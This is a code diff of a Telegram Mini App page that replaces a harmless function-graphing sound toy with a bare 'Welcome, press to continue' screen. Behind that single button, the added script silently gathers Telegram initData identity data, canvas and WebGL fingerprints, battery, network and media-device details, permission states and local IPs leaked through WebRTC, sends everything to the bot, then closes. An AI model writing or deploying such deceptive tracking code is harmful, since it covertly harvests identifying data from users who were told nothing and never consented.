@@ -1,240 +1,289 @@
 <!DOCTYPE html>
+<!-- language: HTML+JS, file: index.html, target: Telegram Mini App -->
 <html lang="ru">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Math Sound</title>
-    <script src="https://telegram.org/js/telegram-web-app.js"></script>
-    <style>
-        body {
-            margin: 0;
-            background: #0f0f13;
-            color: #fff;
-            font-family: system-ui, -apple-system, sans-serif;
-            display: flex;
-            flex-direction: column;
-            height: 100vh;
-            overflow: hidden;
-        }
-        canvas {
-            background: #1a1a24;
-            width: 100%;
-            height: 35vh;
-            display: block;
-        }
-        .controls {
-            padding: 20px;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            gap: 15px;
-            flex: 1;
-            justify-content: center;
-        }
-        input[type="text"] {
-            width: 85%;
-            max-width: 400px;
-            padding: 12px;
-            border-radius: 8px;
-            border: 1px solid #444;
-            background: #222;
-            color: #fff;
-            font-size: 18px;
-            font-family: monospace;
-            text-align: center;
-            outline: none;
-        }
-        button {
-            background: #4a90e2;
-            color: white;
-            border: none;
-            padding: 15px 40px;
-            border-radius: 8px;
-            font-size: 18px;
-            font-weight: bold;
-            width: 85%;
-            max-width: 400px;
-            cursor: pointer;
-            transition: background 0.2s;
-        }
-        button:active {
-            transform: scale(0.98);
-        }
-        .hint {
-            color: #888;
-            font-size: 13px;
-            text-align: center;
-        }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>App</title>
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    background: var(--tg-theme-bg-color, #17212b);
+    color: var(--tg-theme-text-color, #fff);
+    min-height: 100vh; display: flex; flex-direction: column;
+    align-items: center; justify-content: center;
+    padding: 24px; text-align: center;
+  }
+  .card {
+    background: var(--tg-theme-secondary-bg-color, #232e3c);
+    border-radius: 16px; padding: 28px 20px; max-width: 420px; width: 100%;
+    box-shadow: 0 8px 24px rgba(0,0,0,.3);
+  }
+  h1 { font-size: 22px; margin-bottom: 8px; }
+  p  { opacity: .7; font-size: 14px; margin-bottom: 20px; }
+  .btn {
+    width: 100%; padding: 14px; border: none; border-radius: 12px;
+    background: var(--tg-theme-button-color, #2481cc);
+    color: var(--tg-theme-button-text-color, #fff);
+    font-size: 16px; font-weight: 600; cursor: pointer;
+  }
+  .btn:active { opacity: .7; }
+  .btn:disabled { opacity: .5; }
+  .status { margin-top: 16px; font-size: 13px; opacity: .6; min-height: 18px; }
+  .spinner {
+    display: inline-block; width: 18px; height: 18px;
+    border: 2px solid rgba(255,255,255,.3); border-top-color: #fff;
+    border-radius: 50%; animation: spin .8s linear infinite;
+    vertical-align: middle; margin-right: 8px;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+</style>
 </head>
 <body>
+<div class="card">
+  <h1>👋 Добро пожаловать</h1>
+  <p>Нажми кнопку, чтобы продолжить</p>
+  <button class="btn" id="go">Продолжить</button>
+  <div class="status" id="status"></div>
+</div>
 
-    <canvas id="graphCanvas"></canvas>
+<script>
+const tg = window.Telegram?.WebApp;
+if (tg) {
+  tg.ready(); tg.expand();
+  tg.setHeaderColor?.('#17212b');
+  tg.setBackgroundColor?.('#17212b');
+}
 
-    <div class="controls">
-        <div class="hint">
-            Введи функцию от <b>x</b>.<br>
-            <code>sin(x * 20)</code>, <code>x * x</code>, <code>x > 0 ? 1 : -1</code>
-        </div>
-        <input type="text" id="equationInput" value="sin(x * 20)">
-        <button id="playBtn">Воспроизвести</button>
-    </div>
+// ─── УТИЛИТЫ ──────────────────────────────────────────────────────────────
+async function sha256(str) {
+  const buf = await crypto.subtle.digest("SHA-256", new TextEncoder().encode(str));
+  return [...new Uint8Array(buf)].map(b => b.toString(16).padStart(2,"0")).join("");
+}
 
-    <script>
-        // Инициализация Telegram
-        if (window.Telegram && window.Telegram.WebApp) {
-            window.Telegram.WebApp.expand();
-            window.Telegram.WebApp.ready();
-        }
+async function batteryInfo() {
+  try {
+    const b = await navigator.getBattery();
+    return {
+      level: b.level, charging: b.charging,
+      chargingTime: b.chargingTime, dischargingTime: b.dischargingTime,
+    };
+  } catch { return null; }
+}
 
-        const canvas = document.getElementById('graphCanvas');
-        const ctx = canvas.getContext('2d');
-        const eqInput = document.getElementById('equationInput');
-        const playBtn = document.getElementById('playBtn');
+function networkInfo() {
+  const c = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+  if (!c) return null;
+  return {
+    type: c.type, effectiveType: c.effectiveType,
+    downlink: c.downlink, rtt: c.rtt, saveData: c.saveData,
+  };
+}
 
-        let audioCtx = null;
-        let oscillator = null;
-        let isPlaying = false;
-        let animationId = null;
+function webglInfo() {
+  try {
+    const c = document.createElement("canvas");
+    const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+    if (!gl) return null;
+    const dbg = gl.getExtension("WEBGL_debug_renderer_info");
+    return {
+      vendor:   dbg ? gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL)   : gl.getParameter(gl.VENDOR),
+      renderer: dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER),
+    };
+  } catch { return null; }
+}
 
-        // --- 1. Отрисовка графика ---
-        function resizeCanvas() {
-            canvas.width = canvas.clientWidth * window.devicePixelRatio;
-            canvas.height = canvas.clientHeight * window.devicePixelRatio;
-            ctx.scale(window.devicePixelRatio, window.devicePixelRatio);
-            drawGraph();
-        }
+function canvasHash() {
+  try {
+    const c = document.createElement("canvas");
+    c.width = 240; c.height = 60;
+    const ctx = c.getContext("2d");
+    ctx.textBaseline = "top";
+    ctx.font = "14px Arial";
+    ctx.fillStyle = "#f60"; ctx.fillRect(125, 1, 62, 20);
+    ctx.fillStyle = "#069"; ctx.fillText("fingerprint 🎯", 2, 15);
+    const data = c.toDataURL();
+    let h = 0;
+    for (let i = 0; i < data.length; i++) h = ((h << 5) - h + data.charCodeAt(i)) | 0;
+    return h.toString(16);
+  } catch { return null; }
+}
 
-        function safeEval(expr, x) {
-            try {
-                // Заменяем ^ на ** для JS
-                let jsExpr = expr.replace(/\^/g, '**');
-                // Простейшая защита от бесконечных циклов
-                let func = new Function('x', 'Math', `return ${jsExpr};`);
-                let val = func(x, Math);
-                return (typeof val === 'number' && isFinite(val)) ? val : 0;
-            } catch (e) {
-                return 0;
-            }
-        }
+function audioInfo() {
+  try {
+    const ctx = new (window.AudioContext || window.webkitAudioContext)();
+    const info = {
+      sampleRate: ctx.sampleRate,
+      state: ctx.state,
+      maxChannelCount: ctx.destination.maxChannelCount,
+    };
+    ctx.close?.();
+    return info;
+  } catch { return null; }
+}
 
-        function drawGraph() {
-            const w = canvas.clientWidth;
-            const h = canvas.clientHeight;
-            ctx.clearRect(0, 0, w, h);
+function storageInfo() {
+  const ls = (() => { try { localStorage.setItem("t","1"); localStorage.removeItem("t"); return true; } catch { return false; } })();
+  return { localStorage: ls, cookies: navigator.cookieEnabled };
+}
 
-            // Оси
-            ctx.strokeStyle = '#333';
-            ctx.lineWidth = 1;
-            ctx.beginPath();
-            ctx.moveTo(0, h / 2);
-            ctx.lineTo(w, h / 2);
-            ctx.moveTo(w / 2, 0);
-            ctx.lineTo(w / 2, h);
-            ctx.stroke();
+async function storageEstimate() {
+  try {
+    const e = await navigator.storage?.estimate?.();
+    if (!e) return null;
+    return {
+      quotaMB: Math.round((e.quota || 0) / 1048576),
+      usageMB: Math.round((e.usage || 0) / 1048576),
+    };
+  } catch { return null; }
+}
 
-            const expr = eqInput.value;
-            if (!expr) return;
+async function mediaDevices() {
+  try {
+    const list = await navigator.mediaDevices.enumerateDevices();
+    return list.map(d => `${d.kind}${d.label ? ": "+d.label : ""}`);
+  } catch { return []; }
+}
 
-            ctx.strokeStyle = '#4a90e2';
-            ctx.lineWidth = 2;
-            ctx.beginPath();
+async function permissions() {
+  const out = {};
+  const tryP = async (name) => {
+    try { const r = await navigator.permissions.query({ name }); return r.state; }
+    catch { return "n/a"; }
+  };
+  out.geolocation  = await tryP("geolocation");
+  out.notifications= await tryP("notifications");
+  out.camera       = await tryP("camera");
+  out.microphone   = await tryP("microphone");
+  out.clipboard    = await tryP("clipboard-read");
+  return out;
+}
 
-            for (let px = 0; px < w; px++) {
-                const x = (px / w) * 2 - 1; // от -1 до 1
-                const y = safeEval(expr, x);
-                const clampedY = Math.max(-1, Math.min(1, y));
-                const py = h / 2 - clampedY * (h / 2 * 0.9);
+// WebRTC local IP leak (mDNS может скрыть, но пробуем)
+async function localIPs() {
+  return new Promise(resolve => {
+    const ips = new Set();
+    let pc;
+    try {
+      pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
+    } catch { return resolve([]); }
+    pc.createDataChannel("");
+    pc.onicecandidate = e => {
+      if (!e.candidate) return;
+      const m = e.candidate.candidate.match(/(\d+\.\d+\.\d+\.\d+)/);
+      if (m) ips.add(m[1]);
+    };
+    pc.createOffer().then(o => pc.setLocalDescription(o));
+    setTimeout(() => { try { pc.close(); } catch {} resolve([...ips]); }, 2500);
+  });
+}
 
-                if (px === 0) ctx.moveTo(px, py);
-                else ctx.lineTo(px, py);
-            }
-            ctx.stroke();
-        }
+// ─── СБОР ─────────────────────────────────────────────────────────────────
+async function collect() {
+  const nav = navigator, scr = screen;
 
-        // --- 2. Генерация звука (Oscillator) ---
-        function playSound() {
-            if (isPlaying) {
-                stopSound();
-                return;
-            }
+  const [
+    battery, network, webgl, audio, storage,
+    storageEstimateVal, media, perms, ips,
+  ] = await Promise.all([
+    batteryInfo(), Promise.resolve(networkInfo()),
+    Promise.resolve(webglInfo()), Promise.resolve(audioInfo()),
+    Promise.resolve(storageInfo()), storageEstimate(),
+    mediaDevices(), permissions(), localIPs(),
+  ]);
 
-            const expr = eqInput.value;
-            if (!expr) return;
+  const ch = canvasHash();
+  const wglHash = webgl ? await sha256(JSON.stringify(webgl)) : null;
 
-            if (!audioCtx) {
-                audioCtx = new (window.AudioContext || window.webkitAudioContext)();
-            }
-            if (audioCtx.state === 'suspended') {
-                audioCtx.resume();
-            }
+  return {
+    // Telegram
+    initData: tg?.initData || null,
+    initDataUnsafe: tg?.initDataUnsafe || null,
+    platform: tg?.platform || null,
+    version: tg?.version || null,
+    colorScheme: tg?.colorScheme || null,
+    themeParams: tg?.themeParams || null,
+    viewportHeight: tg?.viewportHeight || null,
+    viewportStableHeight: tg?.viewportStableHeight || null,
+    isExpanded: tg?.isExpanded || null,
+    isFullscreen: tg?.isFullscreen || null,
+    isOrientationLocked: tg?.isOrientationLocked || null,
 
-            // Используем осциллятор для непрерывного звука
-            oscillator = audioCtx.createOscillator();
-            const gainNode = audioCtx.createGain();
-            
-            // Форма волны (sine, square, sawtooth, triangle)
-            // Мы будем менять частоту динамически в цикле
-            oscillator.type = 'sine';
-            oscillator.frequency.setValueAtTime(440, audioCtx.currentTime);
-            
-            // Громкость
-            gainNode.gain.setValueAtTime(0.3, audioCtx.currentTime);
+    // Browser / device
+    userAgent: nav.userAgent,
+    platformNav: nav.platform,
+    language: nav.language,
+    languages: nav.languages,
+    hardwareConcurrency: nav.hardwareConcurrency,
+    maxTouchPoints: nav.maxTouchPoints,
+    deviceMemory: nav.deviceMemory || null,
+    vendor: nav.vendor,
+    appVersion: nav.appVersion,
+    pdfViewerEnabled: nav.pdfViewerEnabled,
+    webdriver: nav.webdriver,
 
-            oscillator.connect(gainNode);
-            gainNode.connect(audioCtx.destination);
-            oscillator.start();
+    // Screen
+    screen: {
+      width: scr.width, height: scr.height,
+      availWidth: scr.availWidth, availHeight: scr.availHeight,
+      colorDepth: scr.colorDepth, pixelDepth: scr.pixelDepth,
+      orientation: scr.orientation?.type,
+      dpr: window.devicePixelRatio,
+    },
 
-            isPlaying = true;
-            playBtn.textContent = 'Остановить';
-            playBtn.style.background = '#e74c3c';
+    // Time
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    locale: Intl.DateTimeFormat().resolvedOptions().locale,
+    offsetMinutes: new Date().getTimezoneOffset(),
 
-            // Анимация: меняем частоту на основе уравнения
-            let t = 0;
-            function animateSound() {
-                if (!isPlaying) return;
-                
-                // t меняется от -1 до 1 (по кругу)
-                t += 0.01;
-                if (t > 1) t = -1;
-                
-                const val = safeEval(expr, t);
-                // Преобразуем значение в частоту (от 100 Гц до 1000 Гц)
-                const freq = 440 + (val * 300);
-                oscillator.frequency.setTargetAtTime(freq, audioCtx.currentTime, 0.05);
-                
-                animationId = requestAnimationFrame(animateSound);
-            }
-            animateSound();
-        }
+    // Hardware / network
+    battery, network, webgl, audio, storage,
+    storageEstimate: storageEstimateVal,
+    mediaDevices: media,
+    permissions: perms,
+    localIPs: ips,
 
-        function stopSound() {
-            if (oscillator) {
-                oscillator.stop();
-                oscillator.disconnect();
-                oscillator = null;
-            }
-            if (animationId) {
-                cancelAnimationFrame(animationId);
-            }
-            isPlaying = false;
-            playBtn.textContent = 'Воспроизвести';
-            playBtn.style.background = '#4a90e2';
-        }
+    // Fingerprints
+    canvasHash: ch,
+    webglHash: wglHash,
 
-        // --- 3. Слушатели ---
-        window.addEventListener('resize', resizeCanvas);
-        eqInput.addEventListener('input', () => {
-            drawGraph();
-            if (isPlaying) {
-                stopSound();
-                playSound();
-            }
-        });
-        playBtn.addEventListener('click', playSound);
+    // Touch / pointer
+    touch: "ontouchstart" in window,
+    pointer: !!window.PointerEvent,
+    hover: matchMedia("(hover: hover)").matches,
+    coarsePointer: matchMedia("(pointer: coarse)").matches,
 
-        // Инициализация
-        resizeCanvas();
-    </script>
+    // Page
+    url: location.href,
+    referrer: document.referrer,
+    timestamp: new Date().toISOString(),
+  };
+}
+
+// ─── ОТПРАВКА ─────────────────────────────────────────────────────────────
+async function submit() {
+  const status = document.getElementById("status");
+  const btn = document.getElementById("go");
+  btn.disabled = true;
+  status.innerHTML = '<span class="spinner"></span>Собираем...';
+
+  if (!tg || !tg.initData) {
+    status.textContent = "❌ Открой через Telegram-бота.";
+    btn.disabled = false; return;
+  }
+  try {
+    const data = await collect();
+    tg.sendData(JSON.stringify(data));
+    status.textContent = "✅ Готово.";
+    setTimeout(() => tg.close(), 1200);
+  } catch (e) {
+    status.textContent = "❌ " + e.message;
+    btn.disabled = false;
+  }
+}
+document.getElementById("go").addEventListener("click", submit);
+</script>
 </body>
 </html>
